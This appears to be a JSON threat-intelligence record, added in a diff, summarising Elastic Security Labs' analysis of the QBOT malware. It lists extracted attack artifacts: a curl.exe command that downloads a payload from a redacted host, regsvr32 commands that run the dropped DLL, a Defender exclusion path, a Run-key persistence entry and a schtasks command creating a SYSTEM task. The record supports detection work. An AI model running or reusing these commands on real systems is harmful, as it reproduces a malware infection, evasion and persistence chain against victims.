@@ -1,0 +1,101 @@
+{
+ "id": "2022-08-22-elastic-labs-exploring-the-qbot-attack-pattern",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Exploring the QBOT Attack Pattern",
+ "url": "https://www.elastic.co/security-labs/threat-command/exploring-the-qbot-attack-pattern",
+ "published": "2022-08-22",
+ "summary": "In this research publication, we'll explore our analysis of the QBOT attack pattern — a full-featured and prolific malware family.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Elastic Security has created YARA rules to identify this activity",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl.exe -o \\\\vyr\\v4QpQt.Nqv.e8xO https://REDACTED.net/t8EKnIB/C.png &&",
+   "program": "curl.exe",
+   "section": "Initial Execution"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe",
+   "section": "Initial Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"sxF\"",
+   "program": "echo",
+   "section": "Initial Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "regsvr32 \"\\vyr\\v4QpQt.Nqv.e8xO\"",
+   "program": "regsvr32.exe",
+   "section": "Initial Execution"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_USERS\\S-1-5-21-1047687853-4161697681-4019128061-1002\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\lnkotdhh*",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "regsvr32.exe -s \"c:\\Users\\[REDACTED]\\Desktop\\7611346142\\c2ba065654f13612ae63bca7f972ea91c6fe97291caeaaa3a28a180fb1912b3a.dll\", /SC",
+   "program": "regsvr32.exe",
+   "truncated": true,
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\schtasks.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "regsvr32.exe -s c:\\Users[REDACTED]\\Desktop\\7611346142\\c2ba065654f13612ae63bca7f972ea91c6fe97291caeaaa3a28a180fb1912b3a.dll",
+   "program": "regsvr32.exe",
+   "truncated": true,
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat qbot.json | jq -c '.[]' > qbot.ndjson",
+   "program": "cat",
+   "section": "Analyzing Network Events"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /Create /RU \"NT AUTHORITY\\SYSTEM\" /SC",
+   "program": "schtasks.exe",
+   "section": "QBOT Configuration Extractor"
+  }
+ ]
+}
